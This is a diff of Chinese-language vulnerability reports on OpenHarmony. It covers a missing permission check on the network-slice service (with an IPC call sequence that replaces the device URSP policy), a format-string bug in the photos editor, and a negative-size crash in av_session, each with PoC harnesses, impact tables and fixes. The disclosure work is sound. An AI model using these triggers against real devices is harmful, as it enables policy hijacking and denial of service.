+ */
 
-**影响边界（不夸大）**：未做运行时复现；SELinux 是否限制应用域访问该 SA 未核实（若存在 neverallow 类域隔离，可达性降到系统域内）；URSP 需按 3GPP TS 24.526 合法编码，解析失败会提前返回。因此本文只断言“缺失鉴权的服务面”，不下“任意应用可利用”的结论。
+#include <cstdint>
+#include <cstdio>
+#include <vector>
 
-### 3. 触发条件与前提
+/* ---- the following includes exist in an OH source tree ---------------------
+#include "if_system_ability_manager.h"
+#include "iservice_registry.h"
+#include "system_ability_definition.h"       // NETWORKSLICE_MANAGER_SYS_ABILITY_ID (8301)
+#include "i_networkslice_service.h"          // OHOS.NetManagerStandard.INetworksliceService
+#include "ipc_skeleton.h"
+#include "message_parcel.h"
+---------------------------------------------------------------------------- */
 
-1. 进程可调用 `GetSystemAbility(8301)` 并 IPC 到 netmanager 进程（SELinux 域策略未核实）；
-2. 按公开描述符填 `WriteInterfaceToken`，直接向事务 `SET_NETWORKSLICE_UEPOLICY`（或 INIT / SETSASTATE）发送按 3GPP 编码的 URSP 字节；
-3. 无需任何权限声明或用户交互。
+/* Transaction codes of NetworkSliceInterfaceCode (networkslice_ipc_interface_code.h).
+ * The enum order is also the wire code: OnRemoteRequest looks up memberFuncMap_
+ * by the raw uint32_t sent in the parcel header. */
+enum NetworkSliceCode : uint32_t {
+    SET_NETWORKSLICE_UEPOLICY = 0,       /* write URSP -> overwrite mUePolicyMap[plmn] */
+    NETWORKSLICE_ALLOWEDNSSAI_RPT = 1,   /* inject allowed-NSSAI report */
+    NETWORKSLICE_INIT_UEPOLICY = 2,      /* reset UE policy to initial state */
+    NETWORKSLICE_EHPLMN_RPT = 3,         /* inject EHPLMN report */
+    NETWORKSLICE_GETRSDBYDNN = 4,        /* read route selection descriptor */
+    NETWORKSLICE_GETRSDBYNETCAP = 5,     /* read route selection descriptor */
+    NETWORKSLICE_SETSASTATE = 6,         /* switch the slice capability on/off */
+};
+
+/* Minimal description of the call sequence to run inside an OH process:
+ *
+ *   auto samgr = OHOS::SystemAbilityManagerClient::GetInstance().GetSystemAbilityManager();
+ *   auto remote = samgr->GetSystemAbility(8301);          // no caller check in samgr
+ *   OHOS::MessageParcel data, reply;
+ *   data.WriteInterfaceToken(u"OHOS.NetManagerStandard.INetworksliceService");
+ *   data.WriteInt32(static_cast<int32_t>(ursp.size()));   // 0 < size <= 65535
+ *   for (uint8_t b : ursp) { data.WriteUint8(b); }        // URSP bytes (3GPP TS 24.526)
+ *   remote->SendRequest(SET_NETWORKSLICE_UEPOLICY, data, reply, OHOS::MessageOption());
+ *
+ * Expected: NETMANAGER_EXT_SUCCESS; the device-wide URSP policy is replaced, so
+ * every app's slice/DNN selection is now attacker-controlled.  No permission
+ * declaration and no user interaction is involved on the client side.
+ */
+
+int main(void)
+{
+    std::printf("case=netmanager_ext_networkslice_missing_authz (source-level PoC)\n");
+    std::printf("descriptor: OHOS.NetManagerStandard.INetworksliceService (SA 8301)\n");
+    std::printf("transactions: SET_NETWORKSLICE_UEPOLICY=0 INIT_UEPOLICY=2 SETSASTATE=6 "
+                "(all unauthenticated in networkslice_stub.cpp:32-67)\n");
+    std::printf("build inside an OH tree and send the parcel sequence documented above\n");
+    return 0;
+}
+
+```
+
+**PoC 使用方法**：
+依赖与运行参数以本案 PoC 文件注释、README 及验证驱动为准。
+
+未提供经过独立复跑的完整命令时，报告保留为待补充状态。
 
 ### 4. 影响分析
 
-- **影响模块**：`foundation/communication/netmanager_ext` 的网络切片 SA（8301）。
-- **影响功能**：运营商 URSP 路由策略（全网唯一策略源）、切片开关、切片查询。
-- **影响版本**（2026-12-16 分支实证，详见 `IMPACT_MATRIX.md`）：v5.1、v6.0、v7.0、master 在位；v4.1、v5.0 的 `services` 无 `networkslicemanager` 目录（SA 未引入）→ 未受影响。
-- **严重程度**：Medium（6.6）。可改写其他应用的切片/DNN 选择或拒绝服务；不涉及内存破坏，未核 SELinux。
+**影响的代码模块**：foundation/communication/netmanager_ext
+
+**影响的功能模块**：foundation/communication/netmanager_ext · services/networkslicemanager/src
+
+**影响的 OpenHarmony 版本分支**：
+
+**分支判定（严格口径，仅计 branch_evidence）**
+- v4.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.0: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.1: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v6.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v7.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- master: 🔴 affected（源码实证：master 树三侧源码对照，未运行）
+
+（本案例 6 分支：affected 4 = 源码实证 1 + 符号探测 3；not_affected 2；unknown 0）
+
+**上游版本预测（风险线索，不代替分支证据）**
+- [预测] v4.1: ？ 无上游版本信息，无法预测
+- [预测] v5.0: ？ 无上游版本信息，无法预测
+- [预测] v5.1: ？ 无上游版本信息，无法预测
+- [预测] v6.0: ？ 无上游版本信息，无法预测
+- [预测] v7.0: ？ 无上游版本信息，无法预测
+- [预测] master: ？ 无上游版本信息，无法预测
 
 ### 5. 修复建议
 
-在 `OnRemoteRequest` 的 `memberFuncMap_` 分发前统一校验调用者（只放行电话数据栈），或改用带权限位的分发表：
+在 NetworkSliceStub::OnRemoteRequest 的 memberFuncMap_ 分发之前统一校验调用者身份，只放行电话数据栈（如 IsSystemCalling / 仅允许 cellular_data 的 token），或改用 netmanager_base 的带权限分发表写法：写类事务（SET_NETWORKSLICE_UEPOLICY、NETWORKSLICE_INIT_UEPOLICY、ALLOWEDNSSAI_RPT、EHPLMN_RPT、SETSASTATE）声明 Permission::CONNECTIVITY_INTERNAL，读类（GETRSDBYDNN、GETRSDBYNETCAP）声明 Permission::GET_NETWORK_INFO。本条仅给修改方向，未附可应用补丁（权限 API 接线需平台侧确认）。
 
-```cpp
-if (!NetworkSlicePermission::IsSystemCaller()) {
-    return NETMANAGER_EXT_ERR_PERMISSION_DENIED;
-}
-```
 
-或按 `netmanager_base` 的写法：写类事务声明 `Permission::CONNECTIVITY_INTERNAL`，读类声明 `Permission::GET_NETWORK_INFO`。本条仅给修改方向，未附可应用补丁（权限 API 接线需平台侧确认）。
 
 ---
 
@@ -5429,66 +7725,226 @@ if (!NetworkSlicePermission::IsSystemCaller()) {
 
 | 项目 | 值 |
 |---|---|
-| 组件 | applications/standard/photos（图库图片编辑器 SDK） |
-| 源码文件 | imageEditor/common/src/main/cpp/sdk/src/Base/file/HmcDir.cpp |
-| 关键行号 | `HmcRemoveDirTree` 第 78-114 行；造格式串 85-86 行、`snprintf` 96 行、递归 102 行 |
+| 组件 | applications/standard/photos |
+| 源码文件 | applications/standard/photos/imageEditor/common/src/main/cpp/sdk/src/Base/file/HmcDir.cpp:78-114（HmcRemoveDirTree；L85-86 造格式串、L96 snprintf 使用、L102 递归） |
+| 关键行号 | [78, 114] |
 | CVE 编号 | （新发现） |
-| CWE 分类 | CWE-134（格式串） |
-| 严重程度 | Medium（CVSS 3.1 `AV:L/AC:H/PR:L/UI:N/S:U/C:L/I:L/A:L` = 4.4） |
-| 评级依据 | 目录路径被拼进 `snprintf` 的格式串；`%p` 泄漏指针、`%s` 重排路径、`%n` 可写内存；需路径含 `%`（上游来源未追到底） |
+| CWE 分类 | CWE-134 |
 
-```cpp
-/* HmcDir.cpp:78-96 */
+> 源码片段（`applications/standard/photos/imageEditor/common/src/main/cpp/sdk/src/Base/file/HmcDir.cpp:78-114（HmcRemoveDirTree；L85-86 造格式串、L96 snprintf 使用、L102 递归）` 关键行号 [78, 114]，摘自案例目录 `source_snippet.txt`）：
+
+```c
+
+    return HMC_OK;
+}
+
 INT32 HmcRemoveDirTree(const STRING &dir_path)
 {
-    ...
+    DIR *dir_info = NULL;
+    DIR *dir_temp = NULL;
+    dir_info = opendir(dir_path.c_str());
     char dir_name[PATH_MAX];
     char absolutePath[PATH_MAX];
-    strncpy(dir_name, dir_path.c_str(), sizeof(dir_name)); dir_name[sizeof(dir_name)-1] = '\0';   // 85
-    strncat(dir_name, "/%s", sizeof(dir_name) - strlen(dir_name) - 1);                            // 86 造出格式串
+    strncpy(dir_name, dir_path.c_str(), sizeof(dir_name)); dir_name[sizeof(dir_name)-1] = '\0';
+    strncat(dir_name, "/%s", sizeof(dir_name) - strlen(dir_name) - 1);
 
-    ...
+    if (!dir_info) {
+        LOGW("Failed to open directory %s, errno %d.", dir_path.c_str(), errno);
+        return HMC_ERR;
+    }
+    struct dirent *dirEntry;
     while ((dirEntry = readdir(dir_info))) {
         if (strcmp(dirEntry->d_name, ".") != 0 && strcmp(dirEntry->d_name, "..") != 0) {
-            snprintf(absolutePath, sizeof(absolutePath), dir_name, dirEntry->d_name);   // 96 dir_name 当格式串
-            ...
-            HmcRemoveDirTree(absolutePath);   // 102 递归：子目录名回流
+            // 需要获取文件的完整路径
+            snprintf(absolutePath, sizeof(absolutePath), dir_name, dirEntry->d_name);
+            dir_temp = opendir(absolutePath);
+            // 遍历文件夹，需要先删除子目录的全部文件，再删除父目录
+            if (dir_temp != NULL) {
+                closedir(dir_temp);
+                dir_temp = NULL;
+                HmcRemoveDirTree(absolutePath);
+            } else if (remove(absolutePath)) {
+                LOGW("Failed to delete file %s, errno %d.", absolutePath, errno);
+                closedir(dir_info);
+                return HMC_ERR;
+            }
+        }
+    }
+    rmdir(dir_path.c_str());
+    closedir(dir_info);
+    dirEntry = NULL;
+    return HMC_OK;
+}
+
+INT32 HmcGetDirContents(const STRING &dir, STRING_LIST &entries)
+{
+    // Clear container first
+
 ```
 
 ### 2. 漏洞详细描述
 
-`dir_name` 的前段是调用方给的 `dir_path` 原文，末尾由 L86 追加 `"/%s"`，L96 整串作为 `snprintf` 的格式串使用，唯一可变参数是 `dirEntry->d_name`。于是 `dir_path` 中出现的 `%p` / `%s` / `%n` 都会被当作转换说明符解释（CWE-134）——攻击者数据进入了格式串而非参数列表。递归（L102）还会把 `snprintf` 产出的路径作为下一轮 `dir_path`：只要目录树里存在名字带 `%` 的子目录，它就会成为下一轮的格式串。
+HmcRemoveDirTree 先将 dir_path 拷入 dir_name 并 strncat 上 "/%s"（L85-86），随后在遍历中用 snprintf(absolutePath, sizeof(absolutePath), dir_name, dirEntry->d_name)（L96）——dir_name 成为格式串，路径中的任何 % 都被当作转换说明符解释；唯一的可变参数是 d_name。递归调用（L102）会把 snprintf 产出的 absolutePath 再作为下一轮 dir_path，若子目录名含 % 也会回流进格式串。
 
-**数据流**：`HmcMaterialContent::DeleteDiskFile`（`sdk/src/Service/Material/Entity/HmcMaterialContent.cpp:441-451`）把 `contentId` 拼进 `realPicDir` / `downContentDir` 后传给 `HmcRemoveDirTree`（L445/L451）。**可达性前提**：`contentId` 或素材目录下的子目录名需含 `%`——该字符集在素材导入/下发链路上游，本轮未追到底，如实标注。
+**触发条件**：素材 ID（contentId）或素材目录下的子目录名包含 % 格式说明符（如 %p/%s/%n），删除素材时 HmcRemoveDirTree 处理该路径即触发：L96 的 snprintf 按格式串解释路径，产出被重排的 absolutePath；随后 opendir/remove 作用于该异常路径。
 
-**运行结果（2026-12-16，等价 ASan）**：harness 直接编译 `HmcRemoveDirTree`（L78-114 逐字，gitcode 7.0 == master 同一文件）并传入含格式符的目录名：
+**影响路径**：HmcMaterialContent::DeleteDiskFile（sdk/src/Service/Material/Entity/HmcMaterialContent.cpp:441）把 contentId 拼进路径 → HmcRemoveDirTree（L445/L451）；或 L102 递归把子目录名带入下一轮 dir_path
+
+### 3. PoC 源代码
+
+```c
+/* Reproduction driver for photos HmcRemoveDirTree format-string defect (CWE-134).
+ *
+ * Case: photos_imageeditor_format_string
+ * Defect: applications/standard/photos imageEditor/common/src/main/cpp/sdk/src/Base/file/HmcDir.cpp
+ *   L85: strncpy(dir_name, dir_path.c_str(), ...);       // caller path copied in
+ *   L86: strncat(dir_name, "/%s", ...);                   // then "/%s" appended
+ *   L96: snprintf(absolutePath, sizeof(absolutePath), dir_name, dirEntry->d_name);
+ *        -> any '%' in dir_path is parsed as a conversion specifier; the only
+ *           variadic argument is d_name.
+ *
+ * Same file as tools/harness/repro/photos_fmt/harness.cpp: extracted.inc is the
+ * verbatim function (L78-114, gitcode 7.0 == master, byte-identical); shim.h
+ * provides STRING/INT32/HMC_*/LOGW stand-ins.
+ * Build: bash tools/harness/repro/photos_fmt/build.sh [control]
+ */
+/* Equivalent ASan harness for photos HmcRemoveDirTree format-string defect (CWE-134).
+ *
+ * Case: photos_imageeditor_format_string
+ * Defect: .../imageEditor/common/src/main/cpp/sdk/src/Base/file/HmcDir.cpp
+ *   L85: strncpy(dir_name, dir_path.c_str(), ...);          // caller path copied in
+ *   L86: strncat(dir_name, "/%s", ...);                      // then a %s appended
+ *   L96: snprintf(absolutePath, sizeof(absolutePath), dir_name, dirEntry->d_name);
+ *        ^ dir_name is built from dir_path, so any '%' in the path is parsed as
+ *          a conversion specifier; the only variadic argument is d_name.
+ *
+ * The harness compiles HmcRemoveDirTree verbatim and calls it with directory
+ * names that contain format specifiers:
+ *   ./repro control    plain name          -> deletes tree, returns 0
+ *   ./repro trigger    names with %p / %s / %n -> path is re-interpreted
+ */
+#include "shim.h"
+#include "extracted.inc"
+
+#include <fcntl.h>
+#include <vector>
+
+static void write_file(const std::string& p)
+{
+    int fd = open(p.c_str(), O_CREAT | O_WRONLY, 0644);
+    if (fd >= 0) {
+        ssize_t n = write(fd, "x", 1);
+        (void)n;
+        close(fd);
+    }
+}
+
+static bool exists(const std::string& p)
+{
+    struct stat st;
+    return stat(p.c_str(), &st) == 0;
+}
+
+static int run_one(const std::string& root, const std::string& dirname)
+{
+    std::string d = root + "/" + dirname;
+    mkdir(d.c_str(), 0755);
+    write_file(d + "/file1");
+    mkdir((d + "/sub").c_str(), 0755);
+    write_file(d + "/sub/file2");
+    fprintf(stderr, "[run] HmcRemoveDirTree('%s')\n", d.c_str());
+    fflush(stderr);
+    int rc = HmcRemoveDirTree(d);
+    fprintf(stderr, "[run] rc=%d, dir_still_exists=%d\n", rc, exists(d) ? 1 : 0);
+    fflush(stderr);
+    return rc;
+}
+
+int main(int argc, char** argv)
+{
+    const bool control = (argc > 1 && strcmp(argv[1], "control") == 0);
+    char root[256];
+    snprintf(root, sizeof(root), "/tmp/wt_photos_fmt_%d", (int)getpid());
+    mkdir(root, 0755);
+
+    if (control) {
+        int rc = run_one(root, "plain_dir");
+        fprintf(stderr, "[run] control expect rc=0 and dir removed: rc=%d\n", rc);
+    } else {
+        fprintf(stderr, "== trigger 1: directory name 'd_%%p' ==\n");
+        run_one(root, "d_%p");
+        fprintf(stderr, "== trigger 2: directory name 'd_%%s' ==\n");
+        run_one(root, "d_%s");
+        fprintf(stderr, "== trigger 3: directory name 'd_%%n' ==\n");
+        run_one(root, "d_%n");
+    }
+
+    /* leave the scratch dir for inspection; it is under /tmp */
+    return 0;
+}
 
 ```
-trigger d_%p : [LOGW] Failed to delete file /tmp/wt_photos_fmt_671/d_0x52d000000443/, errno 2.  rc=-1
-trigger d_%s : [LOGW] Failed to delete file /tmp/wt_photos_fmt_671/d_sub/, errno 2.          rc=-1
-trigger d_%n : [LOGW] Failed to delete file /tmp/wt_photos_fmt_671/d_/, errno 2.             rc=-1
-control      : rc=0, dir_still_exists=0（plain_dir 被递归删除）
+
+**PoC 使用方法**：
+['bash tools/harness/repro/photos_fmt/build.sh          # trigger: d_%p / d_%s / d_%n -> 路径被格式串重排', 'bash tools/harness/repro/photos_fmt/build.sh control  # plain dir -> rc=0, 目录删除']
+
+### 4. 影响分析
+
+**影响的代码模块**：applications/standard/photos
+
+**影响的功能模块**：applications/standard/photos · imageEditor/common/src/main/cpp/sdk/src/Base/file
+
+**影响的 OpenHarmony 版本分支**：
+
+**分支判定（严格口径，仅计 branch_evidence）**
+- v4.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.0: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v6.0: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v7.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- master: 🔴 affected（运行实证：验证基线 fdb684d1ea75 上运行复现；证据见第 3 节）
+
+（本案例 6 分支：affected 2 = 运行实证 1 + 符号探测 1；not_affected 4；unknown 0）
+
+**上游版本预测（风险线索，不代替分支证据）**
+- [预测] v4.1: ？ 无上游版本信息，无法预测
+- [预测] v5.0: ？ 无上游版本信息，无法预测
+- [预测] v5.1: ？ 无上游版本信息，无法预测
+- [预测] v6.0: ？ 无上游版本信息，无法预测
+- [预测] v7.0: ？ 无上游版本信息，无法预测
+- [预测] master: ？ 无上游版本信息，无法预测
+
+### 5. 修复建议
+
+不要构造格式串：删掉 L85-86 的 dir_name 缓冲与 strncat，L96 改为 snprintf(absolutePath, sizeof(absolutePath), "%s/%s", dir_path.c_str(), dirEntry->d_name)（并检查返回值）；这样 dir_path/子目录名中的 % 只作为普通字符。见 cases/photos_imageeditor_format_string/patch.diff（镜像 patches/photos_imageeditor_format_string.patch）。
+
+**修复补丁**（`patch.diff`）：
+```diff
+--- a/applications/standard/photos/imageEditor/common/src/main/cpp/sdk/src/Base/file/HmcDir.cpp
++++ b/applications/standard/photos/imageEditor/common/src/main/cpp/sdk/src/Base/file/HmcDir.cpp
+@@ -80,10 +80,7 @@
+     DIR *dir_info = NULL;
+     DIR *dir_temp = NULL;
+     dir_info = opendir(dir_path.c_str());
+-    char dir_name[PATH_MAX];
+     char absolutePath[PATH_MAX];
+-    strncpy(dir_name, dir_path.c_str(), sizeof(dir_name)); dir_name[sizeof(dir_name)-1] = '\0';
+-    strncat(dir_name, "/%s", sizeof(dir_name) - strlen(dir_name) - 1);
+ 
+     if (!dir_info) {
+         LOGW("Failed to open directory %s, errno %d.", dir_path.c_str(), errno);
+@@ -93,7 +90,8 @@
+     while ((dirEntry = readdir(dir_info))) {
+         if (strcmp(dirEntry->d_name, ".") != 0 && strcmp(dirEntry->d_name, "..") != 0) {
+             // 需要获取文件的完整路径
+-            snprintf(absolutePath, sizeof(absolutePath), dir_name, dirEntry->d_name);
++            snprintf(absolutePath, sizeof(absolutePath), "%s/%s",
++                     dir_path.c_str(), dirEntry->d_name);
+             dir_temp = opendir(absolutePath);
+             // 遍历文件夹，需要先删除子目录的全部文件，再删除父目录
+             if (dir_temp != NULL) {
+
 ```
-
-`d_%p` 被展开为 `0x52d000000443`（`d_name` 的 ASan 堆地址）——证明 `%` 确实被当成格式说明符；`d_%n` 的 `%n` 被处理并消耗参数（路径变成 `d_/`）。
-
-### 3. 影响分析
-
-- **影响模块**：`applications/standard/photos` 的图片编辑器 SDK（`HmcDir`）。
-- **影响功能**：素材删除链路 `HmcMaterialContent::DeleteDiskFile` → `HmcRemoveDirTree`。
-- **影响版本**（2026-12-16 分支实证，详见 `IMPACT_MATRIX.md`）：v7.0、master 在位（gitcode；gitee master 停在 6.0 快照）；v4.1 / v5.0 / v5.1 / v6.0 无 `imageEditor` 目录 → 未引入。
-- **严重程度**：Medium（4.4）。`%s` 类可致越界读/崩溃与路径异常，`%n` 具备内存写条件；可达性受“路径含 `%`”这一前提限制。
-
-### 4. 修复建议
-
-不要构造格式串，直接把两段拼起来（并删除 85-86 的 `dir_name` 缓冲/`strncat`）：
-
-```cpp
-snprintf(absolutePath, sizeof(absolutePath), "%s/%s",
-         dir_path.c_str(), dirEntry->d_name);
-```
-
-补丁见 `cases/photos_imageeditor_format_string/patch.diff`（镜像 `patches/photos_imageeditor_format_string.patch`）。
 
 ---
 
@@ -5498,82 +7954,170 @@ snprintf(absolutePath, sizeof(absolutePath), "%s/%s",
 
 | 项目 | 值 |
 |---|---|
-| 组件 | foundation/multimedia/av_session（CJ FFI 桥接层） |
-| 源码文件 | frameworks/cj/src/cj_avsession_utils.cpp |
-| 关键行号 | `InnerSetWantParamsArrayInt` 166-181（`std::vector` 构造 169）；`SetDataParameters` 234-275；`convertCJStructToNative(CArray)` 1062-1068 |
+| 组件 | foundation/multimedia/av_session |
+| 源码文件 | foundation/multimedia/av_session/frameworks/cj/src/cj_avsession_utils.cpp:166-181（InnerSetWantParamsArrayInt；L169 负 size 进 vector 构造） |
+| 关键行号 | [166, 181] |
 | CVE 编号 | （新发现） |
-| CWE 分类 | CWE-1284（数量输入校验不当） |
-| 严重程度 | Medium（CVSS 3.1 `AV:L/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H` = 5.5） |
-| 评级依据 | CParameters.size 按 int64 由调用方给出，负值进 `std::vector` 区间构造抛 `std::length_error`，FFI 无 try/catch → 进程 abort |
+| CWE 分类 | CWE-1284 |
 
-```cpp
-/* cj_avsession_utils.cpp:166-169 */
+> 源码片段（`foundation/multimedia/av_session/frameworks/cj/src/cj_avsession_utils.cpp:166-181（InnerSetWantParamsArrayInt；L169 负 size 进 vector 构造）` 关键行号 [166, 181]，摘自案例目录 `source_snippet.txt`）：
+
+```c
+        for (size_t i = 0; i < size; i++) {
+            ao->Set(i, AAFwk::String::Box(strVec[i]));
+        }
+        wantParams.SetParam(std::string(head->key), ao);
+        return true;
+    }
+    return false;
+}
+
 bool InnerSetWantParamsArrayInt(CParameters* head, WantParams &wantParams)
 {
+    if (head->key == nullptr || head->value == nullptr) { return false; }
     int *intArr = static_cast<int *>(head->value);
-    std::vector<int> intVec(intArr, intArr + head->size);   // 169：head->size 负值 → 区间反向
-    ...
-}
+    std::vector<int> intVec(intArr, intArr + head->size);
+    size_t size = intVec.size();
+    sptr<AAFwk::IArray> ao = new (std::nothrow) AAFwk::Array(size, AAFwk::g_IID_IInteger);
+    if (ao != nullptr) {
+        for (size_t i = 0; i < size; i++) {
+            ao->Set(i, AAFwk::Integer::Box(intVec[i]));
+        }
+        wantParams.SetParam(std::string(head->key), ao);
+        return true;
+    }
+    return false;
 
-/* 调用链上的唯一"校验"：只看外层 CArray.size */
-int32_t convertCJStructToNative(const CArray& cj, AAFwk::WantParams &native)   // 1062
-{
-    if (cj.size > 0) { return SetDataParameters(cj, native); }
-    return CJNO_ERROR;
-}
 ```
 
 ### 2. 漏洞详细描述
 
-`CArray` 为 `{void* head; uint64_t size;}`，数组元素是 `CParameters{valueType, key, value, int64_t size}`（`cj_avsession_prototypes.h:28-43`）。入口 `convertCJStructToNative` 只判外层 `cj.size > 0`；`SetDataParameters` 再按 `head->valueType` 分发，`I32_PTR_TYPE` 走到 `InnerSetWantParamsArrayInt`，第 169 行直接用 `head->size` 作为 `std::vector<int>` 的区间长度——`head->size` 全程没有 `>= 0` 或上界校验。
+convertCJStructToNative(const CArray&, WantParams&) 只检查外层 cj.size > 0 就进入 SetDataParameters；SetDataParameters 逐元素按 head->valueType 分发，I32_PTR_TYPE 进入 InnerSetWantParamsArrayInt，在 L169 直接 std::vector<int> intVec(intArr, intArr + head->size)。head->size 为 CParameters 的 int64 字段、随调用方 IPC 结构而来，代码中没有任何 >=0/上界校验：负值使迭代器区间反向（intArr + size 位于数组之前），libstdc++ 的区间构造按极大长度计算并抛 std::length_error（cannot create std::vector larger than max_size()），异常未被捕获而终止进程。Bool/Double/FD 三个数组辅助函数同样用 head->size 构造 vector，缺同一校验。
 
-负值使 `intArr + head->size` 落到数组之前（迭代器区间反向），libstdc++ 的区间构造按极大长度计算并抛出 `std::length_error`（`cannot create std::vector larger than max_size()`）。FFI 导出函数没有 try/catch，异常越过 C 边界后 `std::terminate` → `SIGABRT`。`InnerSetWantParamsArrayBool` / `Double` / `FD` 同样以 `head->size` 构造容器，缺同一校验。
+**触发条件**：通过 CJ FFI 调用 FfiMultimediaAVSessionDispatchSessionEvent(sessionId, &event, &args)（或 FfiMultimediaAVSessionSetExtras），令 args.size=1、args.head[0] = {valueType=I32_PTR_TYPE, key="k", value=合法 int 数组, size=-1}：外层 size>0 通过，head->size=-1 进入 L169 → std::length_error → abort。
 
-**可达链**：`FfiMultimediaAVSessionDispatchSessionEvent`（`cj_avsession_ffi.cpp:114`）→ `CJAVSessionImpl::DispatchSessionEvent`（`cj_avsession_impl.cpp:233-236`）→ `convertCJStructToNative(args, paras)` → `SetDataParameters` → I32_PTR_TYPE 分支 → `InnerSetWantParamsArrayInt`；另一入口 `FfiMultimediaAVSessionSetExtras`（`cj_avsession_ffi.cpp:60`）→ `SetExtras` 走同一转换路径。
+**影响路径**：FfiMultimediaAVSessionDispatchSessionEvent（cj_avsession_ffi.cpp:114）→ CJAVSessionImpl::DispatchSessionEvent（cj_avsession_impl.cpp:233-236）→ convertCJStructToNative(CArray)（cj_avsession_utils.cpp:1062-1068，仅判 cj.size>0）→ SetDataParameters（:234）→ I32_PTR_TYPE 分支 → InnerSetWantParamsArrayInt（:166）；另一入口 FfiMultimediaAVSessionSetExtras（ffi:60）→ SetExtras（impl:122）→ 同一转换路径
 
 ### 3. PoC 源代码
 
-```cpp
-/* 等价 ASan harness：InnerSetWantParamsArrayInt（L166-181）逐字取自 OH 上游 */
-int values[4] = {1, 2, 3, 4};
-CParameters head = { .valueType = I32_PTR_TYPE, .key = "k", .value = values, .size = -1 };
-InnerSetWantParamsArrayInt(&head, wp);   // L169 → std::vector<int>(values, values - 1)
+```c
+/* Reproduction driver for av_session CJ FFI negative-size vector construction (CWE-1284).
+ *
+ * Case: avsession_cj_array_negsize
+ * Defect: foundation/multimedia/av_session frameworks/cj/src/cj_avsession_utils.cpp
+ *   L166-181 InnerSetWantParamsArrayInt:
+ *     L169: std::vector<int> intVec(intArr, intArr + head->size);
+ *   head->size is the per-element int64_t from the caller's CParameters; only the
+ *   outer CArray.size is checked (> 0).  A negative head->size underflows the
+ *   iterator range and the vector constructor throws std::length_error; the FFI
+ *   export has no try/catch -> process abort.
+ *
+ * Same file as tools/harness/repro/avsession_negsize/harness.cpp: extracted.inc is
+ * the verbatim function (L166-181, gitee master == v6.0 == v7.0); shim.h carries
+ * CParameters (cj_avsession_prototypes.h:38-43) and AAFwk test doubles.
+ * Build: bash tools/harness/repro/avsession_negsize/build.sh [control]
+ */
+/* Equivalent ASan harness for av_session CJ FFI negative-size vector construction.
+ *
+ * Case: avsession_cj_array_negsize
+ * Defect: multimedia_av_session frameworks/cj/src/cj_avsession_utils.cpp:166-181
+ *   InnerSetWantParamsArrayInt(CParameters* head, WantParams& wantParams)
+ *     L169: std::vector<int> intVec(intArr, intArr + head->size);
+ *   head->size is an int64_t supplied by the caller (CParameters.size); only the
+ *   outer CArray.size is checked (>0), the per-element size is never validated.
+ *   A negative head->size makes intArr + size precede the array; the vector range
+ *   constructor computes a huge length and throws std::length_error.  The FFI
+ *   export (FfiMultimediaAVSessionDispatchSessionEvent /
+ *   FfiMultimediaAVSessionSetExtras -> convertCJStructToNative -> SetDataParameters
+ *   -> I32_PTR_TYPE branch) has no try/catch, so the exception reaches the caller
+ *   boundary as a process abort.
+ *
+ *   ./build.sh            trigger: head->size = -1 -> std::length_error -> abort
+ *   ./build.sh control    head->size = 3  -> returns true
+ */
+#include "shim.h"
+
+namespace OHOS {
+namespace AVSession {
+using WantParams = OHOS::AAFwk::WantParams;
+#include "extracted.inc"
+}  // namespace AVSession
+}  // namespace OHOS
+
+int main(int argc, char** argv)
+{
+    const bool control = (argc > 1 && strcmp(argv[1], "control") == 0);
+
+    int values[4] = {1, 2, 3, 4};
+    CParameters head;
+    memset(&head, 0, sizeof(head));
+    head.valueType = 8;                 /* I32_PTR_TYPE in cj_avsession_prototypes.h */
+    head.key = const_cast<char*>("k");
+    head.value = values;
+    head.size = control ? 3 : -1;
+
+    fprintf(stderr, "[run] InnerSetWantParamsArrayInt(key=%s, valueType=%d, size=%lld)\n",
+            head.key, head.valueType, (long long)head.size);
+    fflush(stderr);
+
+    OHOS::AAFwk::WantParams wp;
+    bool ok = OHOS::AVSession::InnerSetWantParamsArrayInt(&head, wp);
+    fprintf(stderr, "[run] returned %d\n", ok ? 1 : 0);
+    return 0;
+}
+
 ```
 
-完整驱动见 `cases/avsession_cj_array_negsize/poc.c`，脚本见 `tools/harness/repro/avsession_negsize/build.sh`。
-
-**运行结果（2026-12-16，等价 ASan）**：
-
-```
-trigger: [run] InnerSetWantParamsArrayInt(key=k, valueType=8, size=-1)
-         terminate called after throwing an instance of 'std::length_error'
-         what():  cannot create std::vector larger than max_size()
-         Aborted (core dumped)                                  -> trigger_exit=134
-control: size=3 -> returned 1                                    -> control_exit=0
-```
-
-函数体与 `cj_avsession_utils.cpp` L166-181 逐行一致（gitee master == v6.0 == v7.0）；`CParameters` 布局照 `cj_avsession_prototypes.h`；`AAFwk::*` 为测试替身。**层级为「等价 ASan」**，未在真机运行。
+**PoC 使用方法**：
+['bash tools/harness/repro/avsession_negsize/build.sh          # trigger -> std::length_error -> SIGABRT(134)', 'bash tools/harness/repro/avsession_negsize/build.sh control  # size=3 -> returned 1, exit 0']
 
 ### 4. 影响分析
 
-- **影响模块**：`foundation/multimedia/av_session` 的 CJ FFI 桥接层。
-- **影响功能**：`FfiMultimediaAVSessionDispatchSessionEvent` / `FfiMultimediaAVSessionSetExtras` 的 WantParams 转换。
-- **影响版本**（2026-12-16 分支实证，详见 `IMPACT_MATRIX.md`）：v5.1（`SetDataParameters` 内联同形）、v6.0、v7.0、master 在位；v4.1、v5.0 无 `frameworks/cj` 目录 → 未引入。
-- **严重程度**：Medium（5.5）。调用方进程 abort，属拒绝服务，不涉及内存破坏或提权。
+**影响的代码模块**：foundation/multimedia/av_session
+
+**影响的功能模块**：foundation/multimedia/av_session · frameworks/cj/src
+
+**影响的 OpenHarmony 版本分支**：
+
+**分支判定（严格口径，仅计 branch_evidence）**
+- v4.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
